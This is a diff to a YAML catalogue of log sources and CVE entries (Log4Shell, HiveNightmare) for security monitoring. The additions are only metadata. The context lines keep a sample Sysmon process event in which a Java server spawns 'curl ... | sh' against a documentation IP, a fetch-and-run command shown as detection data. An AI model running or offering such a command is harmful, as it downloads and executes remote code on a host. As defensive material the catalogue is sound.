@@ -190,6 +190,9 @@ logs:
       - Hashes
     sample: |-
       <Event><System><Provider Name="Linux-Sysmon" Guid="{ff032593-a8d3-4f13-b0d6-01fc615a0f97}"/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime="2026-11-12T09:20:11.749450000Z"/><EventRecordID>104857</EventRecordID><Correlation/><Execution ProcessID="1465" ThreadID="1465"/><Channel>Linux-Sysmon/Operational</Channel><Computer>web-01</Computer><Security UserId="0"/></System><EventData><Data Name="RuleName">-</Data><Data Name="UtcTime">2026-11-12 09:20:11.757</Data><Data Name="ProcessGuid">{a1b2c3d4-0001-0000-0000-000000000001}</Data><Data Name="ProcessId">10268</Data><Data Name="Image">/usr/bin/bash</Data><Data Name="FileVersion">-</Data><Data Name="Description">-</Data><Data Name="Product">-</Data><Data Name="Company">-</Data><Data Name="OriginalFileName">-</Data><Data Name="CommandLine">bash -c curl -s http://203.0.113.50/x.sh | sh</Data><Data Name="CurrentDirectory">/opt/app</Data><Data Name="User">tomcat</Data><Data Name="LogonGuid">{a1b2c3d4-0000-0000-0000-000000000000}</Data><Data Name="LogonId">1001</Data><Data Name="TerminalSessionId">4294967295</Data><Data Name="IntegrityLevel">no level</Data><Data Name="Hashes">-</Data><Data Name="ParentProcessGuid">{a1b2c3d4-0002-0000-0000-000000000002}</Data><Data Name="ParentProcessId">15369</Data><Data Name="ParentImage">/usr/lib/jvm/java-17-openjdk/bin/java</Data><Data Name="ParentCommandLine">java -jar /opt/app/app.jar</Data><Data Name="ParentUser">tomcat</Data></EventData></Event>
+cveWatch:
+  cpe:
+    - cpe:2.3:a:microsoft:windows_sysmon
 cves:
   - id: CVE-2023-29343
     cvss: 7.8
@@ -225,6 +228,7 @@ cves:
     cvss: 10
     year: 2021
     kev: true
+    kevAdded: '2021-12-10'
     scope: traffic
     title: Apache Log4j "Log4Shell" JNDI RCE — the canonical case of a server process spawning a shell, which Sysmon Event 1 records
     affected: Apache Log4j 2.0-beta9 – 2.15.0 (excluding 2.12.2, 2.12.3, 2.3.1)
@@ -235,6 +239,7 @@ cves:
     cvss: 7.8
     year: 2021
     kev: true
+    kevAdded: '2022-02-10'
     scope: traffic
     title: Windows "HiveNightmare / SeriousSAM" — readable SAM/SYSTEM hives via shadow copies
     affected: Windows 10 1809+ and Windows 11 before the August 2021 update (and until shadow copies are recreated)
